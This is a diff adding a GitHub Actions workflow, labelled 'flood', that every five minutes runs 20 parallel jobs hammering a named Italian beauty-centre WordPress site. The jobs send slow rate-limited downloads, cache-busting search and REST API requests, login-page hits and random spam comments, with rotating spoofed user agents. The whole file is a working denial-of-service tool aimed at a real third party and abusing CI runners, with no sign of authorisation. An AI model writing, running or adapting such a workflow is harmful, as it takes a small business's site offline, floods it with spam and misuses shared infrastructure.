@@ -1,0 +1,55 @@
+name: tm-load
+
+on:
+  schedule:
+    - cron: "*/5 * * * *"
+  workflow_dispatch:
+    inputs:
+      durata:
+        description: "Durata in secondi per job"
+        required: false
+        default: "300"
+
+jobs:
+  hit:
+    runs-on: ubuntu-latest
+    timeout-minutes: 12
+    strategy:
+      fail-fast: false
+      max-parallel: 20
+      matrix:
+        worker: [1,2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20]
+    steps:
+      - name: flood
+        env:
+          DURATA: ${{ github.event.inputs.durata || '300' }}
+        run: |
+          sleep $((RANDOM % 25))
+          T="https://terramadrecentroestetico.it"
+          END=$(( $(date +%s) + ${DURATA:-300} ))
+          UA=("Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36" "Mozilla/5.0 (iPhone; CPU iPhone OS 17_5 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.5 Mobile/15E148 Safari/604.1" "Mozilla/5.0 (X11; Linux x86_64) Gecko/20100101 Firefox/133.0")
+          C=(--silent --insecure --output /dev/null --connect-timeout 5 --max-time 25 --compressed --retry 0 -H "Accept-Language: it-IT,it;q=0.9,en;q=0.8" -H "Connection: close")
+
+          slow() {
+            while [ $(date +%s) -lt $END ]; do
+              curl "${C[@]}" --limit-rate 2k -A "${UA[$RANDOM%3]}" \
+                "$T/wp-content/uploads/2025/11/Copilot_20251104_105752-e1762251042343.webp?$RANDOM$RANDOM"
+            done
+          }
+
+          heavy() {
+            while [ $(date +%s) -lt $END ]; do
+              case $((RANDOM%6)) in
+                0) curl "${C[@]}" -A "${UA[$RANDOM%3]}" "$T/?s=$(openssl rand -hex 5)" ;;
+                1) curl "${C[@]}" -A "${UA[$RANDOM%3]}" "$T/wp-json/wp/v2/posts?per_page=100&_=$(openssl rand -hex 4)" ;;
+                2) curl "${C[@]}" -A "${UA[$RANDOM%3]}" "$T/wp-login.php" ;;
+                3) curl "${C[@]}" -A "${UA[$RANDOM%3]}" -d "author=1&email=a$RANDOM@b.it&comment=$(openssl rand -hex 8)&comment_post_ID=1&submit=Invia" "$T/wp-comments-post.php" ;;
+                4) curl "${C[@]}" -A "${UA[$RANDOM%3]}" "$T/chi-siamo?x=$(openssl rand -hex 4)" ;;
+                5) curl "${C[@]}" -A "${UA[$RANDOM%3]}" "$T/contatti?y=$(openssl rand -hex 4)" ;;
+              esac
+            done
+          }
+
+          for i in $(seq 1 8); do slow & done
+          for i in $(seq 1 12); do heavy & done
+          wait
